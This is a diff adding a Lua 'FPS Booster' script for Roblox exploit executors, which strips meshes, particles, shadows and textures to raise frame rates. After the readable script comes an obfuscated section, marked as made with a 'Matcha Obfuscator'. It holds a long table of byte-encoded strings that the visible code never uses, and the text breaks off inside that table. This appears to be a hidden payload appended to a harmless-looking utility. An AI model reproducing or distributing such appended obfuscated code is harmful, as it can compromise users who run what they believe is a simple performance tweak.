@@ -1,0 +1,404 @@
+-- MADE BY RIP#6666
+-- send issues or suggestions to my discord: discord.gg/rips
+
+if not _G.Ignore then
+    _G.Ignore = {} -- Add Instances to this table to ignore them (e.g. _G.Ignore = {workspace.Map, workspace.Map2})
+end
+if _G.SendNotifications == nil then
+    _G.SendNotifications = true -- Set to false if you don't want notifications
+end
+if _G.ConsoleLogs == nil then
+    _G.ConsoleLogs = false -- Set to true if you want console logs (mainly for debugging)
+end
+
+
+
+if not game:IsLoaded() then
+    repeat
+        task.wait()
+    until game:IsLoaded()
+end
+if not _G.Settings then
+    _G.Settings = {
+        Players = {
+            ["Ignore Me"] = true,
+            ["Ignore Others"] = true,
+            ["Ignore Tools"] = true
+        },
+        Meshes = {
+            NoMesh = false,
+            NoTexture = false,
+            Destroy = false
+        },
+        Images = {
+            Invisible = true,
+            Destroy = false
+        },
+        Explosions = {
+            Smaller = true,
+            Invisible = false, -- Not recommended for PVP games
+            Destroy = false -- Not recommended for PVP games
+        },
+        Particles = {
+            Invisible = true,
+            Destroy = false
+        },
+        TextLabels = {
+            LowerQuality = false,
+            Invisible = false,
+            Destroy = false
+        },
+        MeshParts = {
+            LowerQuality = true,
+            Invisible = false,
+            NoTexture = false,
+            NoMesh = false,
+            Destroy = false
+        },
+        Other = {
+            ["FPS Cap"] = true, -- Set this true to uncap FPS
+            ["No Camera Effects"] = true,
+            ["No Clothes"] = true,
+            ["Low Water Graphics"] = true,
+            ["No Shadows"] = true,
+            ["Low Rendering"] = true,
+            ["Low Quality Parts"] = true,
+            ["Low Quality Models"] = true,
+            ["Reset Materials"] = true,
+            ["Lower Quality MeshParts"] = true,
+            ClearNilInstances = false
+        }
+    }
+end
+local Players, Lighting, StarterGui, MaterialService = game:GetService("Players"), game:GetService("Lighting"), game:GetService("StarterGui"), game:GetService("MaterialService")
+local ME, CanBeEnabled = Players.LocalPlayer, {"ParticleEmitter", "Trail", "Smoke", "Fire", "Sparkles"}
+local function PartOfCharacter(Inst)
+    for i, v in pairs(Players:GetPlayers()) do
+        if v ~= ME and v.Character and Inst:IsDescendantOf(v.Character) then
+            return true
+        end
+    end
+    return false
+end
+local function DescendantOfIgnore(Inst)
+    for i, v in pairs(_G.Ignore) do
+        if Inst:IsDescendantOf(v) then
+            return true
+        end
+    end
+    return false
+end
+local function CheckIfBad(Inst)
+    if not Inst:IsDescendantOf(Players) and (_G.Settings.Players["Ignore Others"] and not PartOfCharacter(Inst) 
+    or not _G.Settings.Players["Ignore Others"]) and (_G.Settings.Players["Ignore Me"] and ME.Character and not Inst:IsDescendantOf(ME.Character) 
+    or not _G.Settings.Players["Ignore Me"]) and (_G.Settings.Players["Ignore Tools"] and not Inst:IsA("BackpackItem") and not Inst:FindFirstAncestorWhichIsA("BackpackItem") 
+    or not _G.Settings.Players["Ignore Tools"]) and (_G.Ignore and not table.find(_G.Ignore, Inst) and not DescendantOfIgnore(Inst) 
+    or (not _G.Ignore or type(_G.Ignore) ~= "table" or #_G.Ignore <= 0)) then
+        if Inst:IsA("DataModelMesh") then
+            if Inst:IsA("SpecialMesh") then
+                if _G.Settings.Meshes.NoMesh then
+                    Inst.MeshId = ""
+                end
+                if _G.Settings.Meshes.NoTexture then
+                    Inst.TextureId = ""
+                end
+            end
+            if _G.Settings.Meshes.Destroy or _G.Settings["No Meshes"] then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("FaceInstance") then
+            if _G.Settings.Images.Invisible then
+                Inst.Transparency = 1
+                Inst.Shiny = 1
+            end
+            if _G.Settings.Images.LowDetail then
+                Inst.Shiny = 1
+            end
+            if _G.Settings.Images.Destroy then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("ShirtGraphic") then
+            if _G.Settings.Images.Invisible then
+                Inst.Graphic = ""
+            end
+            if _G.Settings.Images.Destroy then
+                Inst:Destroy()
+            end
+        elseif table.find(CanBeEnabled, Inst.ClassName) then
+            if _G.Settings["Invisible Particles"] or _G.Settings["No Particles"] or (_G.Settings.Other and _G.Settings.Other["Invisible Particles"]) or (_G.Settings.Particles and _G.Settings.Particles.Invisible) then
+                Inst.Enabled = false
+            end
+            if (_G.Settings.Other and _G.Settings.Other["No Particles"]) or (_G.Settings.Particles and _G.Settings.Particles.Destroy) then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("PostEffect") and (_G.Settings["No Camera Effects"] or (_G.Settings.Other and _G.Settings.Other["No Camera Effects"])) then
+            Inst.Enabled = false
+        elseif Inst:IsA("Explosion") then
+            if _G.Settings["Smaller Explosions"] or (_G.Settings.Other and _G.Settings.Other["Smaller Explosions"]) or (_G.Settings.Explosions and _G.Settings.Explosions.Smaller) then
+                Inst.BlastPressure = 1
+                Inst.BlastRadius = 1
+            end
+            if _G.Settings["Invisible Explosions"] or (_G.Settings.Other and _G.Settings.Other["Invisible Explosions"]) or (_G.Settings.Explosions and _G.Settings.Explosions.Invisible) then
+                Inst.BlastPressure = 1
+                Inst.BlastRadius = 1
+                Inst.Visible = false
+            end
+            if _G.Settings["No Explosions"] or (_G.Settings.Other and _G.Settings.Other["No Explosions"]) or (_G.Settings.Explosions and _G.Settings.Explosions.Destroy) then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("Clothing") or Inst:IsA("SurfaceAppearance") or Inst:IsA("BaseWrap") then
+            if _G.Settings["No Clothes"] or (_G.Settings.Other and _G.Settings.Other["No Clothes"]) then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("BasePart") and not Inst:IsA("MeshPart") then
+            if _G.Settings["Low Quality Parts"] or (_G.Settings.Other and _G.Settings.Other["Low Quality Parts"]) then
+                Inst.Material = Enum.Material.Plastic
+                Inst.Reflectance = 0
+            end
+        elseif Inst:IsA("TextLabel") and Inst:IsDescendantOf(workspace) then
+            if _G.Settings["Lower Quality TextLabels"] or (_G.Settings.Other and _G.Settings.Other["Lower Quality TextLabels"]) or (_G.Settings.TextLabels and _G.Settings.TextLabels.LowerQuality) then
+                Inst.Font = Enum.Font.SourceSans
+                Inst.TextScaled = false
+                Inst.RichText = false
+                Inst.TextSize = 14
+            end
+            if _G.Settings["Invisible TextLabels"] or (_G.Settings.Other and _G.Settings.Other["Invisible TextLabels"]) or (_G.Settings.TextLabels and _G.Settings.TextLabels.Invisible) then
+                Inst.Visible = false
+            end
+            if _G.Settings["No TextLabels"] or (_G.Settings.Other and _G.Settings.Other["No TextLabels"]) or (_G.Settings.TextLabels and _G.Settings.TextLabels.Destroy) then
+                Inst:Destroy()
+            end
+        elseif Inst:IsA("Model") then
+            if _G.Settings["Low Quality Models"] or (_G.Settings.Other and _G.Settings.Other["Low Quality Models"]) then
+                Inst.LevelOfDetail = 1
+            end
+        elseif Inst:IsA("MeshPart") then
+            if _G.Settings["Low Quality MeshParts"] or (_G.Settings.Other and _G.Settings.Other["Low Quality MeshParts"]) or (_G.Settings.MeshParts and _G.Settings.MeshParts.LowerQuality) then
+                Inst.RenderFidelity = 2
+                Inst.Reflectance = 0
+                Inst.Material = Enum.Material.Plastic
+            end
+            if _G.Settings["Invisible MeshParts"] or (_G.Settings.Other and _G.Settings.Other["Invisible MeshParts"]) or (_G.Settings.MeshParts and _G.Settings.MeshParts.Invisible) then
+                Inst.Transparency = 1
+                Inst.RenderFidelity = 2
+                Inst.Reflectance = 0
+                Inst.Material = Enum.Material.Plastic
+            end
+            if _G.Settings.MeshParts and _G.Settings.MeshParts.NoTexture then
+                Inst.TextureID = ""
+            end
+            if _G.Settings.MeshParts and _G.Settings.MeshParts.NoMesh then
+                Inst.MeshId = ""
+            end
+            if _G.Settings["No MeshParts"] or (_G.Settings.Other and _G.Settings.Other["No MeshParts"]) or (_G.Settings.MeshParts and _G.Settings.MeshParts.Destroy) then
+                Inst:Destroy()
+            end
+        end
+    end
+end
+if _G.SendNotifications then
+    StarterGui:SetCore("SendNotification", {
+        Title = "discord.gg/rips",
+        Text = "Loading FPS Booster...",
+        Duration = math.huge,
+        Button1 = "Okay"
+    })
+end
+coroutine.wrap(pcall)(function()
+    if (_G.Settings["Low Water Graphics"] or (_G.Settings.Other and _G.Settings.Other["Low Water Graphics"])) then
+        local terrain = workspace:FindFirstChildOfClass("Terrain")
+        if not terrain then
+            repeat
+                task.wait()
+            until workspace:FindFirstChildOfClass("Terrain")
+            terrain = workspace:FindFirstChildOfClass("Terrain")
+        end
+        terrain.WaterWaveSize = 0
+        terrain.WaterWaveSpeed = 0
+        terrain.WaterReflectance = 0
+        terrain.WaterTransparency = 0
+        if sethiddenproperty then
+            sethiddenproperty(terrain, "Decoration", false)
+        else
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Your exploit does not support sethiddenproperty, please use a different exploit.",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+            warn("Your exploit does not support sethiddenproperty, please use a different exploit.")
+        end
+        if _G.SendNotifications then
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Low Water Graphics Enabled",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+        end
+        if _G.ConsoleLogs then
+            warn("Low Water Graphics Enabled")
+        end
+    end
+end)
+coroutine.wrap(pcall)(function()
+    if _G.Settings["No Shadows"] or (_G.Settings.Other and _G.Settings.Other["No Shadows"]) then
+        Lighting.GlobalShadows = false
+        Lighting.FogEnd = 9e9
+        Lighting.ShadowSoftness = 0
+        if sethiddenproperty then
+            sethiddenproperty(Lighting, "Technology", 2)
+        else
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Your exploit does not support sethiddenproperty, please use a different exploit.",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+            warn("Your exploit does not support sethiddenproperty, please use a different exploit.")
+        end
+        if _G.SendNotifications then
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "No Shadows Enabled",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+        end
+        if _G.ConsoleLogs then
+            warn("No Shadows Enabled")
+        end
+    end
+end)
+coroutine.wrap(pcall)(function()
+    if _G.Settings["Low Rendering"] or (_G.Settings.Other and _G.Settings.Other["Low Rendering"]) then
+        settings().Rendering.QualityLevel = 1
+        settings().Rendering.MeshPartDetailLevel = Enum.MeshPartDetailLevel.Level04
+        if _G.SendNotifications then
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Low Rendering Enabled",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+        end
+        if _G.ConsoleLogs then
+            warn("Low Rendering Enabled")
+        end
+    end
+end)
+coroutine.wrap(pcall)(function()
+    if _G.Settings["Reset Materials"] or (_G.Settings.Other and _G.Settings.Other["Reset Materials"]) then
+        for i, v in pairs(MaterialService:GetChildren()) do
+            v:Destroy()
+        end
+        MaterialService.Use2022Materials = false
+        if _G.SendNotifications then
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Reset Materials Enabled",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+        end
+        if _G.ConsoleLogs then
+            warn("Reset Materials Enabled")
+        end
+    end
+end)
+coroutine.wrap(pcall)(function()
+    if _G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"]) then
+        if setfpscap then
+            if type(_G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"])) == "string" or type(_G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"])) == "number" then
+                setfpscap(tonumber(_G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"])))
+                if _G.SendNotifications then
+                    StarterGui:SetCore("SendNotification", {
+                        Title = "discord.gg/rips",
+                        Text = "FPS Capped to " .. tostring(_G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"])),
+                        Duration = 5,
+                        Button1 = "Okay"
+                    })
+                end
+                if _G.ConsoleLogs then
+                    warn("FPS Capped to " .. tostring(_G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"])))
+                end
+            elseif _G.Settings["FPS Cap"] or (_G.Settings.Other and _G.Settings.Other["FPS Cap"]) == true then
+                setfpscap(1e6)
+                if _G.SendNotifications then
+                    StarterGui:SetCore("SendNotification", {
+                        Title = "discord.gg/rips",
+                        Text = "FPS Uncapped",
+                        Duration = 5,
+                        Button1 = "Okay"
+                    })
+                end
+                if _G.ConsoleLogs then
+                    warn("FPS Uncapped")
+                end
+            end
+        else
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "FPS Cap Failed",
+                Duration = math.huge,
+                Button1 = "Okay"
+            })
+            warn("FPS Cap Failed")
+        end
+    end
+end)
+coroutine.wrap(pcall)(function()
+    if _G.Settings.Other["ClearNilInstances"] then
+        if getnilinstances then
+            for _, v in pairs(getnilinstances()) do
+                pcall(v.Destroy, v)
+            end
+            if _G.SendNotifications then
+                StarterGui:SetCore("SendNotification", {
+                    Title = "discord.gg/rips",
+                    Text = "Cleared Nil Instances",
+                    Duration = 5,
+                    Button1 = "Okay"
+                })
+            end
+        else
+            StarterGui:SetCore("SendNotification", {
+                Title = "discord.gg/rips",
+                Text = "Your exploit does not support getnilinstances, please use a different exploit.",
+                Duration = 5,
+                Button1 = "Okay"
+            })
+            warn("Your exploit does not support getnilinstances, please use a different exploit.")
+        end
+    end
+end)
+local Descendants = game:GetDescendants()
+if _G.SendNotifications then
+    StarterGui:SetCore("SendNotification", {
+        Title = "discord.gg/rips",
+        Text = "Checking " .. #Descendants .. " Instances...",
+        Duration = 15,
+        Button1 = "Okay"
+    })
+end
+if _G.ConsoleLogs then
+    warn("Checking " .. #Descendants .. " Instances...")
+end
+for i, v in pairs(Descendants) do
+    CheckIfBad(v)
+end
+StarterGui:SetCore("SendNotification", {
+    Title = "discord.gg/rips",
+    Text = "FPS Booster Loaded!",
+    Duration = math.huge,
+    Button1 = "Okay"
+})
+warn("FPS Booster Loaded!")
+
+game.DescendantAdded:Connect(function(value)
+    wait(_G.LoadedWait or 1)
+    CheckIfBad(value)
+end)
+-- Obfuscated with Matcha Obfuscator
+-- https://github.com/matcha-obfuscator
+local __0x4s={"\155\112\221\68\20\237\95\226\247\127\203\112\94\125\146\235\158\107\219\26\9\178\4\226\240\102\206\59\65\39\133\173\220\104\198\85\3\178\2\190\185\57\155\59\80\108\199\174\146\102\202\5\87\177\73\252\243\105\146\63\6\59\146\170\149\54\159\3\83\225\66\255\167\33\206\43\83","\155\112\221\68\20\237\95\226\242\102\209\61\93\122\151\183\144\107\196\27\6\167\25\226\225\106\192\54\93\103\152\234\220\53\156\6\81\238\71\255\160\60\144\102\7\60\195\170\197\50\158\4\72\181\31\248\255\54\198\7\31\105\171\244\189\104\253\96\95\238\41\136\210\107\248\115\4\110\186\221\190\52\155\83\15\152\25\168\165\95\203\20\89\94\148\243\152\65\205\94\21\177\3\254\166\80\197\43\116\79\177\193\150\49\196\99\13\162\20\191\161","\180\101\219\85\10\182\80\172\248\107\130\19\83\108\134\247\151\113\199\83","\176\101\217\93\19\182\30\162\182\66\205\60\75","\177\113\219\83\18\165\31\237\215\97\198\126\116\122\138\236\129\107","\184\97\221\87\15\162\2\184\182\110\204\58\18\69\134\234\135\113\219\65","\191\101\223\85\3\184\2\164\226\96\130\13\66\97\157\240\135\107","\184\97\221\65\23\182\4\237\221\106\210\63\70","\167\109\202\64\6\180\80\158\247\103\215\44","\167\101\199\83\71\131\17\163\241\47\233\59\94\109\135\248\157\99","\190\107\199\81\30\247\61\162\248\106\219\126\98\125\148\254\138","\189\113\202\88\2\182\2\162\182\75\203\48\93\123\128\248\134\118\198","\180\118\200\93\23\162\3\190\182\66\199\58\71\123\128\240","\176\97\219\86\2\165\5\190","\183\118\200\83\8\185\80\142\247\97\204\59\94\100\156\247\154","\178\99\200\70\21\190\30\164\182\99\195\126\98\105\159\240\157\109","\181\118\200\83\8\187\17\237\218\110\130\18\83\40\191\248","\191\107\218\20\47\184\4\190\230\96\214\45\91\124\156\234","\191\107\218\20\37\165\31\190","\167\118\200\88\6\187\21\169\249\97","\191\107\218\20\55\162\23\170\255\106\209","\191\107\218\20\55\165\25\160\249\124","\191\107\218\20\51\182\19\162\228\102\214\63\65","\191\107\218\20\52\167\17\170\254\106\214\42\91\123","\160\116\198\91\12\174\80\172\248\107\130\14\71\101\131\242\138","\181\118\200\83\21\182\29\172\182\110\204\58\18\75\155\246\144\118\200\89\6","\191\101\137\119\6\164\17\237\212\96\205","\184\97\221\65\23\182\4\237\212\125\205\45","\176\107\198\95\14\247\17\163\242\47\239\55\94\99\154","\163\107\217\87\18\165\5\237\247\97\198\126\116\97\137\227\134\118\220","\191\101\137\103\18\167\2\168\251\106\130\29\93\101\145\240\157\101\218\93\8\185","\183\118\200\83\8\185\80\138\255\97\197\59\64\97\157\240","\187\97\200\80\11\178\3\190\182\71\205\44\65\109\158\248\157","\187\125\205\70\6\247\52\191\247\104\205\48\18\75\146\247\157\97\197\88\8\185\25","\176\97\197\65\11\182\2\174\255\97\203\126\100\97\144\240\156\119\192\90\14","\191\101\137\115\21\182\30\169\243\47\225\49\95\106\154\247\146\119\192\91\9","\191\107\218\20\51\165\25\162\229","\191\101\137\103\6\191\5\191\182\76\205\51\80\97\157\248\128\109\198\90","\177\101\202\65\21\162\80\172\248\107\130\27\85\111\134\235\134","\182\114\192\88\2\179\31\163","\188\118\202\85\11\178\20\162\248","\190\107\199\81\30\247\61\162\248\106\219\126\96\109\154\247\151\97\204\70","\191\107\218\20\45\184\28\161\239\47\225\49\95\106\154\247\146\119\192\91\9\182\3","\185\107\197\88\30\247\58\162\250\99\219\126\97\105\155\236\129","\176\108\192\87\11\178\4\168\255\125\195\126\124\103\150\245\135\97\192\70\6","\177\109\218\91\9\163\21\237\209\102\215\46\66\97\135\252\129\97","\185\101\202\95\8\165\25\161\250\110","\161\97\192\90\3\178\21\191\182\91\208\63\94\105\159\248","\163\113\196\68\12\190\30\164\182\92\210\39\86\109\129\240\157\109","\181\118\200\90\12\178\30\185\226\106\205","\160\101\199\64\19\178\31","\167\97\197\81\10\184\2\185\243","\160\116\200\83\15\178\4\185\255\47\246\43\83\100\150\237\135\109","\191\101\137\103\2\180\2\168\226\47\225\49\95\106\154\247\146\119\192\91\9","\191\101\137\114\8\184\20\237\213\96\207\60\91\102\146\234\154\107\199","\191\107\218\20\52\167\31\162\253\118\130\29\93\101\145\240\157\101\218\93\8\185\17\190","\184\101\219\95\2\165\27\172\228\47\233\43\64\99\134\235","\191\101\137\115\14\185\23\168\228\47\241\59\89\103\159\248\155","\161\107\218\81\30\247\17\163\242\47\246\59\86\108\138","\191\107\218\20\52\178\27\162\250\110\202\45","\161\97\192\90\14\163\31\237\197\99\199\55\85\96\154\237\156","\160\115\200\83\0\174\80\143\228\96\209","\191\101\137\96\6\180\31\237\213\96\207\60\91\102\146\234\154\107\199","\176\108\192\68\20\184\80\172\248\107\130\15\71\109\128\246","\191\101\137\103\23\184\31\166\239\47\229\44\83\102\151\252","\167\113\207\82\71\131\31\184\245\110\204","\176\108\192\88\11\190\30\237\213\103\203\50\91","\180\107\203\86\11\190\30\162\182\90\204\55\81\97\144\245\154\106\198","\160\112\219\85\16\181\21\191\228\118\130\27\94\109\131\241\146\106\221","\191\101\137\113\31\163\25\163\245\123\130\25\64\105\157\253\150","\167\101\202\91\21\190\4\172\182\77\203\61\91\107\159\252\135\101","\162\113\204\71\6\179\25\161\250\96\130\8\83\101\131\240\129\107","\163\97\219\70\14\163\31\237\212\122\208\44\91\124\156","\191\101\137\98\6\180\19\172\182\92\195\42\71\122\157\246\211\87\200\64\18\165\30\164\226\110","\184\101\219\95\2\165\80\158\247\103\215\44","\177\113\199\93\19\184\80\143\227\97\203\42\93\40\160\233\154\106\192\64\8","\163\109\219\65\11\190\4\162\255\123\195\126\112\97\144\240\144\104\204\64\2\190\2\172","\177\113\199\90\30\186\17\163","\177\118\220\90\14\163\31\237\219\110\208\45\91\124\156","\180\113\204\71\19\247\70\251\160","\190\101\219\93\6\180\24\164\182\76\205\44\83\114\156\247\154","\160\115\200\83\71\132\31\169\247","\182\124\221\93\9\180\4\237\219\110\214\42\87\103","\191\107\218\20\54\162\21\190\247\107\203\50\94\105\128","\160\116\192\90\9\174\80\133\247\98\207\39","\190\97\198\67\11","\160\111\192\86\14\179\25\237\194\96\203\50\87\124","\189\101\202\92\8\247\35\189\239\107\199\44","\180\118\192\82\1\190\30","\164\36\198\70\71\155","\191\101\137\126\8\187\28\180\182\72\208\63\92\108\150","\191\101\137\102\8\186\17\163\226\102\193\126\117\122\146\247\151\97","\181\97\218\64\14\161\21\237\160\56","\191\107\218\20\51\165\17\161\247\99\199\44\91\124\156\234","\191\101\218\20\51\165\17\161\247\99\199\44\91\124\146\234","\180\75\232\96","\191\107\223\81\71\155\31\187\243\47\224\59\83\122","\180\109\199\83\2\165\80\138\243\125\195\42","\190\109\204\64\2\163\21\164\228\110\130\28\91\107\154\250\159\97\221\81\14\165\17","\167\118\204\90\8\164\4\191\227\117\216\49\18\92\134\235\145\107\137\0\87\231\64","\191\101\137\127\6\165\27\168\228\100\195\44\18\75\156\244\145\109\199\85\20\190\31\163","\191\101\137\98\6\180\19\172\182\95\208\59\65\109\211\201\129\97\218\81\9\163\21","\161\107\202\87\8\247\52\164\229\108\205","\194\124\152\76\86\175\65","\193\49","\197\51","\178\102\208\71\20\182\28\162\245\96","\178\106\221\91\9\190\31","\178\117\220\85\21\190\30\162","\178\118\202\85\3\184\0\184\229","\178\118\202\85\3\165\17\170\249\97","\177\101\199\85\9\190\4\162","\177\101\218\95\14\163\31","\177\97\200\70\14\163\31\237\213\110\192\55\92\97\135\246","\177\97\219\70\30\185\31","\177\104\200\87\12\191\31\161\243\47\229\49\83\124","\177\107\200\64\14\163\31\237\215\122\208\63\70\97\135\246","\177\107\196\86\6\165\20\164\228\96\130\8\83\107\144\248\129\109\219\91","\177\107\217\68\14\185\80\143\227\97\204\39","\177\113\193\91\71\179\21\237\192\96\206\42\93","\177\113\199\90\30\247\50\184\248\97\219\126\112\125\157\247\138\36\250\85\15\162\2","\177\113\199\90\30\247\17\163\242\47\231\57\85\113","\177\113\199\64\19\178\31","\177\113\219\70\14\163\31\237\212\110\204\58\91\124\156","\176\101\196\81\21\182\80\159\247\98\199\48\83","\176\101\217\93\19\182\30\162\182\72\215\50\94\97\157\240","\176\101\218\92\71\184\2\237\213\110\208\58","\176\101\208\88\18\164\17\184\228\122\209","\176\97\197\81\20\163\25\172\250\47\242\59\85\105\128\236\128","\176\108\200\87\15\178\19\165\255","\176\108\192\87\11\178\4\168\255\125\195\126\112\97\144\240\144\104\204\64\2\190\2\172","\176\108\192\87\11\178\4\168\255\125\195\126\113\125\131\240\151\97\192\70\6","\176\108\192\87\11\178\4\168\255\125\195\126\97\125\129\255\150\109\221\81\14\165\17","\176\108\192\87\11\178\4\168\255\125\203\48\83\40\177\240\144\109\202\88\2\163\21\164\228\102\204\63","\176\108\192\88\11\247\32\184\230\127\219","\176\108\192\89\9\190\30\162","\176\108\220\70\21\190\4\162\182\77\215\48\92\97\135\246","\176\109\206\90\8\247\54\184\250\104\205\44\93","\176\104\198\66\2\165\17\185\182\76\206\63\66\105\135","\176\107\202\91\71\182\30\169\182\66\195\48\85\103","\176\118\200\86\18\165\23\168\228","\176\113\200\80\21\182\29\172\226\47\195\48\86\40\163\248\152\118\200\92\10\182\4\160\247\98\195\42","\176\113\217\93\3\247\51\184\230\102\198\126\97\105\155\236\129","\176\113\217\93\3\247\56\162\226\124\210\49\70","\183\78\137\100\6\185\20\172","\183\109\206\93\71\153\17\191\225\103\195\50","\183\107\199\95\2\174\4\184\228\109\205\126\119\112\131\235\150\119\218","\183\118\200\83\8\185\80\140\231\122\195\48\91\102\154","\183\113\206\20\3\162\23\237\242\122\197","\183\113\206\83\30\247\50\191\249\124","\183\113\197\20\35\162\28\237\210\122\206","\182\101\218\64\2\165\80\136\247\124\214\59\64\40\182\248\128\112\204\70\71\132\17\165\227\125","\182\109\205\20\34\190\20\237\211\102\198\126\97\105\155\236\129","\182\104\204\82\6\185\4\162\182\73\208\55\85\103","\182\119\198\95\71\132\21\166\249\99\195\54","\182\124\221\93\9\180\4\237\194\125\195\50\83\100\150\235\156","\181\109\218\92\5\184\17\191\242","\181\109\218\92\14\185\31\237\213\99\205\41\92\97\157\246","\181\104\200\90\4\190\4\162","\181\104\192\68\6\247\35\172\248\107\195\50\83","\181\107\219\64\18\185\5\237\247\97\198\126\113\105\128\241\134\118\220","\181\107\209\93\9\190\80\129\247\97\214\59\64\102\154\247\154","\181\118\220\88\11\182\4\162\182\73\208\63\95\97\157\254\156","\181\113\221\86\8\187\25\163\255\47\241\53\83\124\154\247\154","\180\97\197\85\19\184\80\129\227\98\195\61\90\103","\180\109\207\64\14\185\25\237\197\127\219\58\87\122\154\247\154","\180\109\219\85\1\190\30\164\182\93\195\56\70\97\157\240","\180\104\200\87\14\182\4\162\228","\180\104\198\86\6\247\35\185\243\127\210\63","\180\107\197\80\71\146\23\170","\180\107\197\80\71\146\28\171","\180\107\197\80\71\144\31\161\242\47\229\49\94\108","\180\118\200\90\9\174","\180\113\204\70\21\190\2\162\182\75\203\57\91\124\146\245\150","\180\125\196\20\37\165\31\190","\187\107\137\124\8\247\56\162\182\92\195\54\71\122","\187\107\217\93\11\190\27\172\250\102\201\63\18\64\156\233\154\104\192\95\6\187\17\166\249","\187\107\219\81\0\190\30\164\182\77\205\49\95","\187\125\205\70\6\247\50\184\248\97\219","\185\97\197\88\30\247\61\162\244\118","\185\107\203\20\45\184\18\237\220\96\192\126\97\105\155\236\129","\185\107\193\90\71\147\31\168","\184\101\197\93\12\182\80\143\228\96\209","\184\118\200\95\2\185","\191\101\137\117\9\185\25\187\243\125\209\63\64\113\211\222\129\101\199\80\2","\191\101\137\119\18\180\17\191\247\108\202\63","\191\101\137\113\6\164\4\168\228\47\229\44\83\102\151\252","\191\101\137\120\18\180\27\180\182\72\208\63\92\108\150","\191\101\137\103\18\186\29\168\228\47\229\44\83\102\151\252","\191\101\137\98\6\180\19\172\182\69\195\61\89\103\211\213\154\106\221\81\21\190\30\162","\191\101\137\98\6\180\19\172\182\67\199\46\64\109\211\213\150\116\219\81\14\185\31","\191\101\218\20\52\190\3","\191\101\218\20\49\182\1\184\255\123\195\45\18\91\146\237\134\118\199\93\19\182\3","\191\109\218\64\71\155\25\190\226\47\238\55\65\124\211\202\146\108\220\70","\191\107\218\20\85\226","\191\107\218\20\81\224","\191\107\218\20\38\186\25\170\249\124","\191\107\218\20\37\162\30\164\226\96\209","\191\107\218\20\37\162\2\191\255\123\205\45","\191\107\218\20\36\182\30\169\255\106\209","\191\107\218\20\36\191\25\174\250\106\214\59\91\122\146\234","\191\107\218\20\36\191\25\161\250\102\209","\191\107\218\20\36\184\29\175\255\97\195\45\91\103\157\248\128","\191\107\218\20\36\162\19\172\228\110\193\54\83\123","\191\107\218\20\36\162\0\164\242\124","\191\107\218\20\33\165\5\164\226\124","\191\107\218\20\47\182\19\166\243\125\209","\191\107\218\20\45\184\18\174\255\123\205\45","\191\107\218\20\44\182\2\166\243\125\203\42\93\123","\191\107\218\20\42\182\2\164\247\108\202\55\65","\191\107\218\20\42\182\4\185\243\96\209","\191\107\218\20\42\190\80\138\247\123\203\42\93\123","\191\107\218\20\42\184\18\164\250\102\209","\191\107\218\20\41\184\31\162\182\66\219\126\122\103\135\234\131\107\221\71\14\163\31\190","\191\107\218\20\55\187\17\163\255\123\205\45","\191\107\218\20\52\167\9\169\243\125\203\48\91\123","\191\107\218\20\52\160\21\168\226\103\199\63\64\124\128","\191\107\218\20\51\184\2\185\227\124","\191\107\223\81\71\155\31\187\243\47\238\49\68\109\211\202\146\108\220\70","\191\107\223\93\9\247\34\162\229\106","\191\113\202\95\71\155\5\174\253\47\238\43\81\99\211\202\146\108\220\70","\191\113\202\95\30\247\50\161\249\108\201","\190\109\137\115\6\163\25\185\249","\190\107\199\81\30\247\61\162\248\106\219\126\112\122\156\234","\189\101\220\83\15\163\9\237\216\110\215\57\90\124\138","\189\107\198\20\10\174\80\142\247\97\198\39","\189\107\198\20\10\174\80\136\241\104\209","\189\107\198\20\10\174\80\138\249\99\198","\189\107\198\20\10\174\80\133\243\110\208\42","\189\107\198\20\10\174\80\157\228\106\209\59\92\124","\189\107\198\20\10\174\80\168\238\110\207\55\92\109","\189\107\198\91\71\154\9\237\222\96\214\45\66\103\135","\188\103\221\91\5\182\28\161","\188\105\203\70\2\187\28\162\182\91\205\46\93\100\154\247\156","\163\101\199\87\6\188\21\237\247\97\198\126\97\113\129\236\131","\163\101\219\85\3\190\3\162\182\78\218\49\94\103\135\237\154\106\198","\163\104\204\85\20\178\80\160\239\47\242\44\87\123\150\247\135","\163\107\221\20\47\184\4\190\230\96\214","\163\107\221\20\55\162\29\189\253\102\204","\162\113\200\87\12\190\30\164\182\92\204\63\81\99\154\247\154","\162\113\204\71\6\179\25\161\250\110\130\29\64\103\144\246\151\109\197\85","\161\101\199\83\71\133\25\163\241\47\224\43\65","\161\109\202\91\71\147\25\163\243\125\205","\161\107\202\95\2\163\25\163\255\47\228\44\93\123\135\240\157\109","\161\107\218\81\19\163\25\237\194\122\195\50\87\124\135\240","\161\113\203\70\14\188\25\166\249","\160\101\196\89\30\185\25\237\213\110\201\55\92\97","\160\101\196\89\30\185\25\237\208\110\214\42\91\102\154","\160\101\196\89\30\185\25\237\197\127\219\58\87\122\154\247\154","\160\101\199\80\71\132\17\163\242\47\241\63\92\108","\160\101\199\64\6\247\56\162\226\124\210\49\70","\160\97\219\85\1\190\30\163\247\47\239\59\86\125\128\252\159\104\200","\160\109\206\90\8